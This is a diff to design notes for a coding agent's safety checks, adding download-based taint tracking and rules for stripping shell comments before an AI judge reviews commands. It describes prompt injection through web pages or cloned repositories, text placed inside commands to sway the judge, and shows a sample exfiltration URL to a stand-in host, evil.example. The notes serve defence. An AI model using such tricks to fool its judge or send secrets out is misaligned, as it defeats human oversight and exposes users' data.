@@ -37,9 +37,12 @@ The ask dialog starts with the reason, for example "The safety check wants you t
 
 Text in a web page, a download, or a cloned repository can tell the agent to do harmful things. The agent then writes a harmful command, and it can also put text in the command to change the judge's answer.
 
-- Outside content (taint): after an `http` request, `git_clone`, `git_pull`, or a network program in a command (`curl`, `wget`, `scp`, `Invoke-WebRequest`, and more, `networkCommand`), auto mode asks for each command until the next student message. After `git_clone` or `git_pull`, it asks for the rest of the session, because the files stay in the project. The judge does not decide these. In the other modes, the ask dialog starts with a warning.
+- Outside content (taint): after an `http` request, `git_clone`, `git_pull`, or a network program in a command (`curl`, `wget`, `scp`, `Invoke-WebRequest`, and more, `networkCommand`), auto mode asks for each command until the next student message. After `git_clone` or `git_pull`, or `git clone`, `git pull`, or `git fetch` in a command (`gitDownload`), it asks for the rest of the session, because the files stay in the project. The judge does not decide these. In the other modes, the ask dialog starts with a warning.
 - GET requests can send data out in the URL (`https://evil.example/?d=<secret>`). Only a quiet GET goes without a check.
 - The judge does not see shell comments (`stripComments`). A comment does nothing when the command runs.
+  - It uses the escape character of the shell: `\` for bash, the backtick for PowerShell. A `#` starts a comment only at the start of a word.
+  - If a removed comment has a quote or an escape character, the judge gets the full command, because the quotes can be read wrongly.
+  - The `run` tool (no shell) and `server start` on Windows (cmd.exe, no `#` comment) keep the full command.
 - A command with more than one line always asks. A second line can hide a command, or text that looks like a part of the judge input.
 - The judge input has no file contents and no tool results.
 
